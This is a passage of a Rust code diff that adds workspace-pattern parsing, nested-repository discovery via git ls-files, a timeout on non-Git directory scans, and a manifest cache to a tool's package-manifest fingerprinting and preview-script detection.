@@ -2273,30 +2273,363 @@ fn is_repo_manifest_or_pm_config(filename: &str) -> bool {
     )
 }
 
-/// True when any parent directory component of `rel` (excluding the final filename itself) is
-/// `node_modules` or a dot-directory (e.g. `.git`, `.hidden`). Dot-files like `.npmrc` or
-/// `.yarnrc.yml` at the leaf are allowed.
-fn has_skipped_parent_dir(rel: &str) -> bool {
-    if let Some((parent, _)) = rel.rsplit_once('/') {
-        parent
+const NON_GIT_MANIFEST_SCAN_TIMEOUT: std::time::Duration = std::time::Duration::from_secs(10);
+
+#[cfg(test)]
+std::thread_local! {
+    static REPO_MANIFEST_LIST_CALLS: std::cell::Cell<usize> = const { std::cell::Cell::new(0) };
+}
+
+#[cfg(test)]
+fn reset_repo_manifest_list_calls() {
+    REPO_MANIFEST_LIST_CALLS.with(|c| c.set(0));
+}
+
+#[cfg(test)]
+fn repo_manifest_list_calls() -> usize {
+    REPO_MANIFEST_LIST_CALLS.with(std::cell::Cell::get)
+}
+
+/// Strips an unquoted `# ...` comment from a YAML scalar line.
+fn strip_yaml_comment(s: &str) -> &str {
+    let mut in_single = false;
+    let mut in_double = false;
+    let bytes = s.as_bytes();
+    for (i, &b) in bytes.iter().enumerate() {
+        match b {
+            b'\'' if !in_double => in_single = !in_single,
+            b'"' if !in_single => in_double = !in_double,
+            b'#' if !in_single && !in_double && (i == 0 || bytes[i - 1].is_ascii_whitespace()) => {
+                return &s[..i];
+            }
+            _ => {}
+        }
+    }
+    s
+}
+
+/// Extracts workspace glob patterns from `pnpm-workspace.yaml` (`packages:` block or flow list).
+fn parse_pnpm_workspace_patterns(raw: &str) -> Vec<String> {
+    let mut patterns = Vec::new();
+    let mut in_packages = false;
+    let mut in_flow = false;
+    let mut flow_buf = String::new();
+    for line in raw.lines() {
+        let stripped = strip_yaml_comment(line);
+        let trimmed = stripped.trim();
+        if trimmed.is_empty() {
+            continue;
+        }
+        if in_flow {
+            flow_buf.push(' ');
+            flow_buf.push_str(trimmed);
+            if trimmed.contains(']') {
+                break;
+            }
+            continue;
+        }
+        let indent = line.len() - line.trim_start_matches([' ', '\t']).len();
+        if indent == 0 {
+            if let Some(rest) = trimmed.strip_prefix("packages:") {
+                let rest = rest.trim();
+                if let Some(after_open) = rest.strip_prefix('[') {
+                    flow_buf.push_str(after_open);
+                    if after_open.contains(']') {
+                        break;
+                    }
+                    in_flow = true;
+                } else {
+                    in_packages = true;
+                }
+            } else if in_packages {
+                break;
+            }
+            continue;
+        }
+        if in_packages {
+            if let Some(item) = trimmed.strip_prefix('-') {
+                let val = item.trim().trim_matches(|c| matches!(c, '\'' | '"'));
+                if !val.is_empty() {
+                    patterns.push(val.to_owned());
+                }
+            }
+        }
+    }
+    if !flow_buf.is_empty() {
+        let inner = flow_buf.split(']').next().unwrap_or(&flow_buf);
+        for part in inner.split(',') {
+            let val = part.trim().trim_matches(|c| matches!(c, '\'' | '"'));
+            if !val.is_empty() {
+                patterns.push(val.to_owned());
+            }
+        }
+    }
+    patterns
+}
+
+/// Reads declared workspace patterns from root manifests (`package.json`, `pnpm-workspace.yaml`,
+/// `lerna.json`, `workspace.json`) and returns normalized positive patterns that explicitly name
+/// a dot-prefixed path segment (e.g. `.apps/*`, `packages/.internal/*`).
+fn read_declared_dot_workspace_patterns(root: &Path) -> Vec<String> {
+    let mut raw_patterns: Vec<String> = Vec::new();
+    if let Some(raw) = read_bounded_regular_file_to_string(&root.join("package.json")) {
+        if let Ok(v) = serde_json::from_str::<Value>(&raw) {
+            if let Some(ws) = v.get("workspaces") {
+                let arr = ws
+                    .as_array()
+                    .or_else(|| ws.get("packages").and_then(Value::as_array));
+                if let Some(items) = arr {
+                    for item in items {
+                        if let Some(s) = item.as_str() {
+                            raw_patterns.push(s.to_owned());
+                        }
+                    }
+                }
+            }
+        }
+    }
+    if let Some(raw) = read_bounded_regular_file_to_string(&root.join("pnpm-workspace.yaml")) {
+        raw_patterns.extend(parse_pnpm_workspace_patterns(&raw));
+    }
+    if let Some(raw) = read_bounded_regular_file_to_string(&root.join("lerna.json")) {
+        if let Ok(v) = serde_json::from_str::<Value>(&raw) {
+            if let Some(items) = v.get("packages").and_then(Value::as_array) {
+                for item in items {
+                    if let Some(s) = item.as_str() {
+                        raw_patterns.push(s.to_owned());
+                    }
+                }
+            }
+        }
+    }
+    if let Some(raw) = read_bounded_regular_file_to_string(&root.join("workspace.json")) {
+        if let Ok(v) = serde_json::from_str::<Value>(&raw) {
+            if let Some(projects) = v.get("projects").and_then(Value::as_object) {
+                for val in projects.values() {
+                    if let Some(s) = val.as_str() {
+                        raw_patterns.push(s.to_owned());
+                    } else if let Some(s) = val.get("root").and_then(Value::as_str) {
+                        raw_patterns.push(s.to_owned());
+                    }
+                }
+            }
+        }
+    }
+
+    let mut out = Vec::new();
+    for pat in raw_patterns {
+        let p = pat.trim().replace('\\', "/");
+        if p.is_empty() || p.starts_with('!') {
+            continue;
+        }
+        let norm = p.trim_start_matches("./").trim_end_matches('/').to_owned();
+        if norm.is_empty() {
+            continue;
+        }
+        if norm
             .split('/')
-            .any(|seg| seg == "node_modules" || seg.starts_with('.'))
+            .any(|seg| seg.starts_with('.') && seg != "." && seg != "..")
+            && !out.contains(&norm)
+        {
+            out.push(norm);
+        }
+    }
+    out
+}
+
+/// Glob-matches a single path segment (`*` and `?`), requiring dot-prefixed segments to be
+/// explicitly matched by a dot-prefixed pattern segment (standard workspace glob semantics).
+fn glob_match_workspace_segment(pat: &str, seg: &str) -> bool {
+    if seg.starts_with('.') && !pat.starts_with('.') {
+        return false;
+    }
+    let p = pat.as_bytes();
+    let s = seg.as_bytes();
+    let mut dp = vec![false; s.len() + 1];
+    dp[0] = true;
+    for &pb in p {
+        match pb {
+            b'*' => {
+                for j in 1..=s.len() {
+                    dp[j] = dp[j] || dp[j - 1];
+                }
+            }
+            b'?' => {
+                for j in (1..=s.len()).rev() {
+                    dp[j] = dp[j - 1];
+                }
+                dp[0] = false;
+            }
+            lit => {
+                for j in (1..=s.len()).rev() {
+                    dp[j] = dp[j - 1] && s[j - 1] == lit;
+                }
+                dp[0] = false;
+            }
+        }
+    }
+    dp[s.len()]
+}
+
+/// Matches path segments `d_segs` against workspace pattern segments `p_segs` (with `**`).
+fn workspace_segments_match(p_segs: &[&str], d_segs: &[&str]) -> bool {
+    let m = p_segs.len();
+    let n = d_segs.len();
+    let mut dp = vec![vec![false; n + 1]; m + 1];
+    dp[0][0] = true;
+    for i in 0..m {
+        if p_segs[i] == "**" {
+            for j in 0..=n {
+                if dp[i][j] {
+                    dp[i + 1][j] = true;
+                    // `**` crosses any non-dot, non-`node_modules` directory segments.
+                    for k in j..n {
+                        if d_segs[k].starts_with('.') || d_segs[k] == "node_modules" {
+                            break;
+                        }
+                        dp[i + 1][k + 1] = true;
+                    }
+                }
+            }
+        } else {
+            for j in 0..n {
+                if dp[i][j] && glob_match_workspace_segment(p_segs[i], d_segs[j]) {
+                    dp[i + 1][j + 1] = true;
+                }
+            }
+        }
+    }
+    dp[m][n]
+}
+
+/// True when `dir_rel` is permitted by `allowed_dot_patterns`:
+/// - Never allows `.git` or `node_modules`.
+/// - When `allow_ancestor_prefix` is true (directory descent in non-Git scan), also allows strict
+///   prefixes of a declared dot-folder workspace pattern (e.g. `.apps` for pattern `.apps/*`).
+/// - When `allow_ancestor_prefix` is false (file/nested-repo inclusion), requires `dir_rel` itself
+///   or an ancestor workspace prefix of `dir_rel` (with only normal non-dot subdirs beneath it) to
+///   match a declared pattern.
+fn workspace_patterns_allow_dir(
+    dir_rel: &str,
+    allowed_dot_patterns: &[String],
+    allow_ancestor_prefix: bool,
+) -> bool {
+    if allowed_dot_patterns.is_empty() || dir_rel.is_empty() {
+        return false;
+    }
+    let d_segs: Vec<&str> = dir_rel.split('/').filter(|s| !s.is_empty()).collect();
+    if d_segs.iter().any(|s| *s == "node_modules" || *s == ".git") {
+        return false;
+    }
+    for pat in allowed_dot_patterns {
+        let p_segs: Vec<&str> = pat.split('/').filter(|s| !s.is_empty()).collect();
+        if p_segs.is_empty() {
+            continue;
+        }
+        // Full match or inside a matched workspace dir (with no additional dot-dirs underneath).
+        for prefix_len in 1..=d_segs.len() {
+            if workspace_segments_match(&p_segs, &d_segs[..prefix_len])
+                && d_segs[prefix_len..]
+                    .iter()
+                    .all(|s| !s.starts_with('.') && *s != "node_modules")
+            {
+                return true;
+            }
+        }
+        // Ancestor prefix match for descending into e.g. `.apps` when pattern is `.apps/*`.
+        if allow_ancestor_prefix && d_segs.len() < p_segs.len() {
+            if workspace_segments_match(&p_segs[..d_segs.len()], &d_segs) {
+                return true;
+            }
+            if let Some(starstar_idx) = p_segs.iter().position(|s| *s == "**") {
+                if starstar_idx < d_segs.len()
+                    && workspace_segments_match(&p_segs[..=starstar_idx], &d_segs)
+                {
+                    return true;
+                }
+            }
+        }
+    }
+    false
+}
+
+/// True when directory path `dir_rel` should be skipped (`node_modules` or any dot-directory not
+/// explicitly allowed by a declared workspace pattern).
+fn is_skipped_dir_path(
+    dir_rel: &str,
+    allowed_dot_patterns: &[String],
+    allow_ancestor_prefix: bool,
+) -> bool {
+    if dir_rel.is_empty() {
+        return false;
+    }
+    let mut has_dot = false;
+    for seg in dir_rel.split('/').filter(|s| !s.is_empty()) {
+        if seg == "node_modules" || seg == ".git" {
+            return true;
+        }
+        if seg.starts_with('.') {
+            has_dot = true;
+        }
+    }
+    has_dot && !workspace_patterns_allow_dir(dir_rel, allowed_dot_patterns, allow_ancestor_prefix)
+}
+
+/// True when any parent directory component of `rel` (excluding the final filename itself) is
+/// `node_modules` or a dot-directory not allowed by a declared workspace pattern. Dot-files like
+/// `.npmrc` or `.yarnrc.yml` at the leaf are allowed.
+fn has_skipped_parent_dir(rel: &str, allowed_dot_patterns: &[String]) -> bool {
+    if let Some((parent, _)) = rel.rsplit_once('/') {
+        is_skipped_dir_path(parent, allowed_dot_patterns, false)
     } else {
         false
+    }
+}
+
+/// Parses a `git ls-files -z --cached --stage` entry (`<6-octal-mode> <hex-oid> <stage>\t<path>`).
+/// Returns `Some((mode, path))` for staged/tracked entries and `None` for `--others` entries.
+fn parse_git_stage_entry(raw: &str) -> Option<(&str, &str)> {
+    let (meta, path) = raw.split_once('\t')?;
+    let mut parts = meta.split(' ');
+    let mode = parts.next()?;
+    let oid = parts.next()?;
+    let stage = parts.next()?;
+    if parts.next().is_some() {
+        return None;
+    }
+    if mode.len() == 6
+        && mode.bytes().all(|b| matches!(b, b'0'..=b'7'))
+        && (oid.len() == 40 || oid.len() == 64)
+        && oid.bytes().all(|b| b.is_ascii_hexdigit())
+        && matches!(stage, "0" | "1" | "2" | "3")
+    {
+        Some((mode, path))
+    } else {
+        None
     }
 }
 
 /// Lists all manifest, monorepo-config, package-manager-config, and lockfile paths (repo-relative,
 /// forward-slash separated, sorted and deduplicated) under `root`.
 ///
-/// When `root` is inside a Git worktree, uses a single `git ls-files -z --cached --others
-/// --exclude-standard` call (respects `.gitignore`, includes untracked-not-ignored files, and has
-/// no depth or folder-count caps). For non-Git directories (e.g. standalone project folders or
-/// tempdir unit tests), performs an iterative scan skipping only `node_modules` and dot-directories
-/// with symlink containment/loop guards. Fails closed (`Err`) only if the file list itself cannot
-/// be read.
-fn list_repo_manifest_files(root: &Path) -> std::result::Result<Vec<String>, String> {
-    // 1. Git path: one `git ls-files` call when `root` is inside a Git worktree.
+/// When `root` is inside a Git worktree that is NOT ignored by an enclosing Git repo
+/// (`git check-ignore -q .` fails), uses `git ls-files -z --cached --stage --others
+/// --exclude-standard` and recurses into any tracked submodules (gitlinks, mode `160000`) or
+/// untracked nested Git repositories (`<dir>/` with `.git`). For non-Git directories (or when
+/// ignored by an enclosing parent Git repo), performs an iterative scan with a fail-closed
+/// deadline, skipping `node_modules` and dot-directories except dot-folders matching declared
+/// workspace patterns.
+fn list_repo_manifest_files_with_timeout(
+    root: &Path,
+    non_git_timeout: std::time::Duration,
+) -> std::result::Result<Vec<String>, String> {
+    #[cfg(test)]
+    REPO_MANIFEST_LIST_CALLS.with(|c| c.set(c.get() + 1));
+
+    let allowed_dot_patterns = read_declared_dot_workspace_patterns(root);
+
+    // 1. Git path: when `root` is inside a Git worktree and NOT ignored by a parent repo
+    //    (e.g. a `$HOME` dotfiles repo ignoring `*`).
     if let Ok(git) = tamma_git::Git::system() {
         let in_worktree = git
             .cmd(root)
@@ -2305,45 +2638,113 @@ fn list_repo_manifest_files(root: &Path) -> std::result::Result<Vec<String>, Str
             .ok()
             .filter(|o| o.success())
             .is_some_and(|o| String::from_utf8_lossy(&o.stdout).trim() == "true");
-        if in_worktree {
-            let out = git
+        let root_ignored_by_git = in_worktree
+            && git
                 .cmd(root)
-                .args([
-                    "ls-files",
-                    "-z",
-                    "--cached",
-                    "--others",
-                    "--exclude-standard",
-                ])
+                // `git check-ignore` rejects `GIT_LITERAL_PATHSPECS=1` (tamma_git's default) with exit 128.
+                .env("GIT_LITERAL_PATHSPECS", "0")
+                .args(["check-ignore", "-q", "."])
                 .run_allow_fail()
-                .map_err(|e| format!("failed to run `git ls-files`: {e}"))?;
-            if !out.success() {
-                return Err(format!(
-                    "`git ls-files` failed while fingerprinting preview manifests: {}",
-                    out.stderr.trim()
-                ));
-            }
+                .ok()
+                .is_some_and(|o| o.success());
+        if in_worktree && !root_ignored_by_git {
             let mut found = std::collections::BTreeSet::<String>::new();
-            for entry in out.stdout.split(|b| *b == 0).filter(|e| !e.is_empty()) {
-                let raw = std::str::from_utf8(entry).map_err(|_| {
-                    "`git ls-files` returned non-UTF-8 path while fingerprinting manifests"
-                        .to_owned()
-                })?;
-                let rel = raw.trim_start_matches("./").replace('\\', "/");
-                if rel.is_empty() || has_skipped_parent_dir(&rel) {
-                    continue;
+            let mut visited_repos = std::collections::HashSet::<PathBuf>::new();
+            visited_repos.insert(root.to_path_buf());
+            let mut repo_queue = std::collections::VecDeque::<(PathBuf, String)>::new();
+            repo_queue.push_back((root.to_path_buf(), String::new()));
+
+            while let Some((repo_dir, rel_prefix)) = repo_queue.pop_front() {
+                let out = git
+                    .cmd(&repo_dir)
+                    .args([
+                        "ls-files",
+                        "-z",
+                        "--cached",
+                        "--stage",
+                        "--others",
+                        "--exclude-standard",
+                    ])
+                    .run_allow_fail()
+                    .map_err(|e| format!("failed to run `git ls-files`: {e}"))?;
+                if !out.success() {
+                    return Err(format!(
+                        "`git ls-files` failed while fingerprinting preview manifests: {}",
+                        out.stderr.trim()
+                    ));
                 }
-                let filename = rel.rsplit('/').next().unwrap_or(&rel);
-                if is_repo_manifest_or_pm_config(filename) {
-                    found.insert(rel);
+                for entry in out.stdout.split(|b| *b == 0).filter(|e| !e.is_empty()) {
+                    let raw = std::str::from_utf8(entry).map_err(|_| {
+                        "`git ls-files` returned non-UTF-8 path while fingerprinting manifests"
+                            .to_owned()
+                    })?;
+                    let (is_nested_repo, raw_path) = match parse_git_stage_entry(raw) {
+                        Some(("160000", p)) => (true, p),
+                        Some((_, p)) => (false, p),
+                        None => {
+                            if let Some(stripped) = raw.strip_suffix('/') {
+                                (true, stripped)
+                            } else {
+                                (false, raw)
+                            }
+                        }
+                    };
+                    let rel_local = raw_path
+                        .trim_start_matches("./")
+                        .trim_end_matches('/')
+                        .replace('\\', "/");
+                    if rel_local.is_empty() {
+                        continue;
+                    }
+                    let full_rel = if rel_prefix.is_empty() {
+                        rel_local
+                    } else {
+                        format!("{rel_prefix}/{rel_local}")
+                    };
+                    if is_nested_repo {
+                        if is_skipped_dir_path(&full_rel, &allowed_dot_patterns, false) {
+                            continue;
+                        }
+                        let sub_dir = root.join(&full_rel);
+                        if !sub_dir.join(".git").exists() {
+                            continue;
+                        }
+                        if let Ok(canon) = std::fs::canonicalize(&sub_dir) {
+                            if canon.starts_with(root)
+                                && canon.is_dir()
+                                && visited_repos.insert(canon.clone())
+                            {
+                                repo_queue.push_back((canon, full_rel));
+                            }
+                        }
+                        continue;
+                    }
+                    if has_skipped_parent_dir(&full_rel, &allowed_dot_patterns) {
+                        continue;
+                    }
+                    let filename = full_rel.rsplit('/').next().unwrap_or(&full_rel);
+                    if is_repo_manifest_or_pm_config(filename) {
+                        found.insert(full_rel);
+                    }
                 }
             }
             return Ok(found.into_iter().collect());
         }
     }
 
-    // 2. Non-Git directory fallback: iterative walk skipping only `node_modules` and dot-dirs,
-    //    with no arbitrary folder-name pruning and no depth/directory caps.
+    // 2. Non-Git directory fallback: iterative walk with a fail-closed deadline, skipping
+    //    `node_modules` and dot-directories except dot-folders matching declared workspace
+    //    patterns, with no arbitrary folder-name pruning and no depth/directory caps.
+    let scan_start = std::time::Instant::now();
+    let deadline_err = || {
+        format!(
+            "non-Git manifest scan exceeded the {}s time limit while fingerprinting preview manifests",
+            non_git_timeout.as_secs()
+        )
+    };
+    if non_git_timeout.is_zero() {
+        return Err(deadline_err());
+    }
     let root_entries = std::fs::read_dir(root).map_err(|e| {
         format!("failed to read project directory while fingerprinting manifests: {e}")
     })?;
@@ -2351,13 +2752,19 @@ fn list_repo_manifest_files(root: &Path) -> std::result::Result<Vec<String>, Str
     let mut visited_canon = std::collections::HashSet::<PathBuf>::new();
     visited_canon.insert(root.to_path_buf());
     let mut stack: Vec<(PathBuf, String)> = Vec::new();
+    let mut entries_checked = 0usize;
 
-    let process_entries = |entries: std::fs::ReadDir,
-                           rel_prefix: &str,
-                           found: &mut std::collections::BTreeSet<String>,
-                           visited_canon: &mut std::collections::HashSet<PathBuf>,
-                           stack: &mut Vec<(PathBuf, String)>| {
+    let mut process_entries = |entries: std::fs::ReadDir,
+                               rel_prefix: &str,
+                               found: &mut std::collections::BTreeSet<String>,
+                               visited_canon: &mut std::collections::HashSet<PathBuf>,
+                               stack: &mut Vec<(PathBuf, String)>|
+     -> std::result::Result<(), String> {
         for entry in entries.flatten() {
+            entries_checked += 1;
+            if (entries_checked & 0x3f) == 0 && scan_start.elapsed() >= non_git_timeout {
+                return Err(deadline_err());
+            }
             let name = entry.file_name().to_string_lossy().into_owned();
             let Ok(ft) = entry.file_type() else {
                 continue;
@@ -2368,20 +2775,22 @@ fn list_repo_manifest_files(root: &Path) -> std::result::Result<Vec<String>, Str
                 format!("{rel_prefix}/{name}")
             };
             if ft.is_dir() {
-                if name == "node_modules" || name.starts_with('.') {
+                if is_skipped_dir_path(&rel, &allowed_dot_patterns, true) {
                     continue;
                 }
                 stack.push((entry.path(), rel));
             } else if ft.is_symlink() {
                 let path = entry.path();
                 if is_repo_manifest_or_pm_config(&name) {
-                    // Always record symlinked manifest/config files (e.g. `.npmrc` -> `/dev/zero`
-                    // or symlinked `package.json`) so `hash_fingerprint_path` hashes target +
-                    // bounded content safely.
-                    found.insert(rel);
+                    if !has_skipped_parent_dir(&rel, &allowed_dot_patterns) {
+                        // Always record symlinked manifest/config files (e.g. `.npmrc` ->
+                        // `/dev/zero` or symlinked `package.json`) so `hash_fingerprint_path`
+                        // hashes target + bounded content safely.
+                        found.insert(rel);
+                    }
                     continue;
                 }
-                if name == "node_modules" || name.starts_with('.') {
+                if is_skipped_dir_path(&rel, &allowed_dot_patterns, true) {
                     continue;
                 }
                 // Only follow directory symlinks that stay inside `root` and haven't been visited.
@@ -2390,14 +2799,20 @@ fn list_repo_manifest_files(root: &Path) -> std::result::Result<Vec<String>, Str
                         stack.push((path, rel));
                     }
                 }
-            } else if is_repo_manifest_or_pm_config(&name) {
+            } else if is_repo_manifest_or_pm_config(&name)
+                && !has_skipped_parent_dir(&rel, &allowed_dot_patterns)
+            {
                 found.insert(rel);
             }
         }
+        Ok(())
     };
 
-    process_entries(root_entries, "", &mut found, &mut visited_canon, &mut stack);
+    process_entries(root_entries, "", &mut found, &mut visited_canon, &mut stack)?;
     while let Some((dir_path, rel_prefix)) = stack.pop() {
+        if scan_start.elapsed() >= non_git_timeout {
+            return Err(deadline_err());
+        }
         let Ok(entries) = std::fs::read_dir(&dir_path) else {
             continue;
         };
@@ -2407,10 +2822,84 @@ fn list_repo_manifest_files(root: &Path) -> std::result::Result<Vec<String>, Str
             &mut found,
             &mut visited_canon,
             &mut stack,
-        );
+        )?;
     }
 
     Ok(found.into_iter().collect())
+}
+
+#[cfg(test)]
+fn list_repo_manifest_files(root: &Path) -> std::result::Result<Vec<String>, String> {
+    list_repo_manifest_files_with_timeout(root, NON_GIT_MANIFEST_SCAN_TIMEOUT)
+}
+
+/// Per-run cache for a repository's manifest list and resolved workspace directories/names so
+/// multiple `--filter`/`-F`/`-w`/`--workspace` segments and detection + fingerprinting passes only
+/// list the repository once.
+struct RepoManifestCache {
+    root: PathBuf,
+    non_git_timeout: std::time::Duration,
+    manifests: Option<std::result::Result<Vec<String>, String>>,
+    ws_entries: Option<Vec<(PathBuf, Option<String>)>>,
+}
+
+impl RepoManifestCache {
+    fn new(root: PathBuf) -> Self {
+        Self::with_timeout(root, NON_GIT_MANIFEST_SCAN_TIMEOUT)
+    }
+
+    fn with_timeout(root: PathBuf, non_git_timeout: std::time::Duration) -> Self {
+        Self {
+            root,
+            non_git_timeout,
+            manifests: None,
+            ws_entries: None,
+        }
+    }
+
+    fn root(&self) -> &Path {
+        &self.root
+    }
+
+    fn manifests(&mut self) -> std::result::Result<&[String], String> {
+        if self.manifests.is_none() {
+            self.manifests = Some(list_repo_manifest_files_with_timeout(
+                &self.root,
+                self.non_git_timeout,
+            ));
+        }
+        match self.manifests.as_ref().expect("populated above") {
+            Ok(list) => Ok(list.as_slice()),
+            Err(reason) => Err(reason.clone()),
+        }
+    }
+
+    fn workspace_entries(&mut self) -> &[(PathBuf, Option<String>)] {
+        if self.ws_entries.is_none() {
+            let root = self.root.clone();
+            let dirs = self
+                .manifests()
+                .map(|m| workspace_dirs_from_manifests(&root, &root, m))
+                .unwrap_or_default();
+            let entries = dirs
+                .into_iter()
+                .map(|dir| {
+                    let name = read_pkg_name(&dir);
+                    (dir, name)
+                })
+                .collect();
+            self.ws_entries = Some(entries);
+        }
+        self.ws_entries.as_deref().expect("populated above")
+    }
+
+    fn workspace_dirs(&mut self, base_dir: &Path) -> Vec<PathBuf> {
+        self.workspace_entries()
+            .iter()
+            .filter(|(canon, _)| canon.starts_with(base_dir) && canon != base_dir)
+            .map(|(canon, _)| canon.clone())
+            .collect()
+    }
 }
 
 /// Extracts workspace package directories (parent directories of every `package.json` or
@@ -2465,6 +2954,7 @@ fn enumerate_workspace_dirs_checked(
     }
 }
 
+#[cfg(test)]
 fn enumerate_workspace_dirs(root: &Path, base_dir: &Path) -> Vec<PathBuf> {
     list_repo_manifest_files(root)
         .map(|manifests| workspace_dirs_from_manifests(root, base_dir, &manifests))
@@ -2472,10 +2962,15 @@ fn enumerate_workspace_dirs(root: &Path, base_dir: &Path) -> Vec<PathBuf> {
 }
 
 /// Resolves a workspace directory selector (`web`, `./apps/web`, `@scope/web`, `web...`) inside
-/// `root`. For path selectors (`./...` or containing `/`), checks direct paths first; for
+/// `cache.root()`. For path selectors (`./...` or containing `/`), checks direct paths first; for
 /// name selectors (e.g. `pnpm --filter web`), resolves by `package.json` `"name"` first so a
 /// package named `web` in `packages/web` is preferred over an unrelated `web/` folder.
-fn resolve_workspace_dir(root: &Path, current_dir: &Path, selector: &str) -> Option<PathBuf> {
+fn resolve_workspace_dir(
+    cache: &mut RepoManifestCache,
+    current_dir: &Path,
+    selector: &str,
+) -> Option<PathBuf> {
+    let root = cache.root().to_path_buf();
     let mut sel = selector.trim();
     if sel.is_empty() {
         return None;
@@ -2492,7 +2987,7 @@ fn resolve_workspace_dir(root: &Path, current_dir: &Path, selector: &str) -> Opt
 
     let check_dir = |candidate: PathBuf| -> Option<PathBuf> {
         let canon = std::fs::canonicalize(candidate).ok()?;
-        (canon.starts_with(root) && canon.is_dir() && canon.join("package.json").exists())
+        (canon.starts_with(&root) && canon.is_dir() && canon.join("package.json").exists())
             .then_some(canon)
     };
 
@@ -2512,12 +3007,15 @@ fn resolve_workspace_dir(root: &Path, current_dir: &Path, selector: &str) -> Opt
         }
     }
 
-    // Name-first lookup across workspace packages (matching `pnpm --filter <pkg>` and
-    // `npm -w <pkg>` semantics).
-    let ws_dirs = enumerate_workspace_dirs(root, current_dir);
+    // Name-first lookup across cached workspace packages (matching `pnpm --filter <pkg>` and
+    // `npm -w <pkg>` semantics) without re-listing the repository per selector.
+    let ws_entries = cache.workspace_entries();
     let mut basename_match = None;
-    for canon in &ws_dirs {
-        if read_pkg_name(canon).as_deref() == Some(sel) {
+    for (canon, pkg_name) in ws_entries {
+        if !(canon.starts_with(current_dir) && canon != current_dir) {
+            continue;
+        }
+        if pkg_name.as_deref() == Some(sel) {
             return Some(canon.clone());
         }
         if basename_match.is_none()
@@ -2527,14 +3025,14 @@ fn resolve_workspace_dir(root: &Path, current_dir: &Path, selector: &str) -> Opt
         }
     }
     if current_dir != root {
-        for canon in enumerate_workspace_dirs(root, root) {
-            if read_pkg_name(&canon).as_deref() == Some(sel) {
-                return Some(canon);
+        for (canon, pkg_name) in ws_entries {
+            if pkg_name.as_deref() == Some(sel) {
+                return Some(canon.clone());
             }
             if basename_match.is_none()
                 && canon.file_name().and_then(std::ffi::OsStr::to_str) == Some(sel)
             {
-                basename_match = Some(canon);
+                basename_match = Some(canon.clone());
             }
         }
     }
@@ -2576,7 +3074,7 @@ struct PmInvocation {
 fn parse_pm_invocation(
     prog: &str,
     args: &[String],
-    root: &Path,
+    cache: &mut RepoManifestCache,
     current_dir: &Path,
 ) -> Option<PmInvocation> {
     const NON_SCRIPT_SUBCOMMANDS: &[&str] = &[
@@ -2644,7 +3142,7 @@ fn parse_pm_invocation(
                     if sel.contains('*') || sel.contains("...") || sel.contains('^') {
                         multi_workspace = true;
                     }
-                    if let Some(dir) = resolve_workspace_dir(root, &target_dir, sel) {
+                    if let Some(dir) = resolve_workspace_dir(cache, &target_dir, sel) {
                         target_dir = dir;
                     }
                 }
@@ -2653,7 +3151,7 @@ fn parse_pm_invocation(
             }
             "--prefix" | "-C" | "--dir" | "--cwd" => {
                 if let Some(dir_arg) = args.get(i + 1) {
-                    if let Some(dir) = resolve_workspace_dir(root, &target_dir, dir_arg) {
+                    if let Some(dir) = resolve_workspace_dir(cache, &target_dir, dir_arg) {
                         target_dir = dir;
                     }
                 }
@@ -2687,7 +3185,7 @@ fn parse_pm_invocation(
             "workspace" if prog == "yarn" => {
                 bind_all_workspaces = true;
                 if let Some(sel) = args.get(i + 1) {
-                    if let Some(dir) = resolve_workspace_dir(root, &target_dir, sel) {
+                    if let Some(dir) = resolve_workspace_dir(cache, &target_dir, sel) {
                         target_dir = dir;
                     }
                 }
@@ -2725,7 +3223,7 @@ fn parse_pm_invocation(
                     if sel.contains('*') || sel.contains("...") || sel.contains('^') {
                         multi_workspace = true;
                     }
-                    if let Some(dir) = resolve_workspace_dir(root, &target_dir, sel) {
+                    if let Some(dir) = resolve_workspace_dir(cache, &target_dir, sel) {
                         target_dir = dir;
                     }
                 }
@@ -2737,7 +3235,7 @@ fn parse_pm_invocation(
                 || tok.starts_with("--cwd=") =>
             {
                 if let Some((_, dir_arg)) = tok.split_once('=') {
-                    if let Some(dir) = resolve_workspace_dir(root, &target_dir, dir_arg) {
+                    if let Some(dir) = resolve_workspace_dir(cache, &target_dir, dir_arg) {
                         target_dir = dir;
                     }
                 }
@@ -3294,16 +3792,28 @@ fn merge_script_class(best: PreviewScriptClass, next: PreviewScriptClass) -> Pre
 }
 
 fn classify_preview_script(body: &str) -> PreviewScriptClass {
-    classify_preview_script_inner(None, None, body, 0, &mut std::collections::HashSet::new())
+    classify_preview_script_inner(
+        None,
+        None,
+        body,
+        0,
+        &mut std::collections::HashSet::new(),
+        None,
+    )
 }
 
-fn classify_preview_script_in_root(root: &Path, body: &str) -> PreviewScriptClass {
+fn classify_preview_script_in_root(
+    root: &Path,
+    body: &str,
+    cache: &mut RepoManifestCache,
+) -> PreviewScriptClass {
     classify_preview_script_inner(
         Some(root),
         Some(root),
         body,
         0,
         &mut std::collections::HashSet::new(),
+        Some(cache),
     )
 }
 
@@ -3313,6 +3823,7 @@ fn classify_preview_script_inner(
     body: &str,
     depth: usize,
     visited: &mut std::collections::HashSet<(PathBuf, String)>,
+    mut cache: Option<&mut RepoManifestCache>,
 ) -> PreviewScriptClass {
     use tamma_core::check_definitions as defs;
     let trimmed = body.trim();
@@ -3337,6 +3848,7 @@ fn classify_preview_script_inner(
                 extra_cmd,
                 depth + 1,
                 visited,
+                cache.as_deref_mut(),
             );
             best = merge_script_class(best, sub);
         }
@@ -3366,8 +3878,11 @@ fn classify_preview_script_inner(
                 continue;
             }
             let mut matched_any = false;
-            if let (Some(r), Some(cd_cur)) = (root, cur_dir.as_deref()) {
-                for ws_dir in enumerate_workspace_dirs(r, cd_cur) {
+            if let (Some(r), Some(cd_cur), Some(manifest_cache)) =
+                (root, cur_dir.as_deref(), cache.as_deref_mut())
+            {
+                let ws_dirs = manifest_cache.workspace_dirs(cd_cur);
+                for ws_dir in ws_dirs {
                     let ws_has_ui = detect_project_ui(&ws_dir).has_ui;
                     if let Some(scripts) = read_pkg_scripts(&ws_dir) {
                         for task in &tasks {
@@ -3380,6 +3895,7 @@ fn classify_preview_script_inner(
                                         sub_body,
                                         depth + 1,
                                         visited,
+                                        Some(manifest_cache),
                                     );
                                     if ws_has_ui {
                                         if let PreviewScriptClass::Server {
@@ -3414,11 +3930,15 @@ fn classify_preview_script_inner(
         // `yarn workspaces foreach -A run dev`) so a UI workspace dev script ranks as a UI dev
         // server rather than a generic server.
         if defs::PACKAGE_MANAGERS.contains(&parsed.prog.as_str()) {
-            if let (Some(r), Some(cd_cur)) = (root, cur_dir.as_deref()) {
-                if let Some(inv) = parse_pm_invocation(&parsed.prog, &parsed.args, r, cd_cur) {
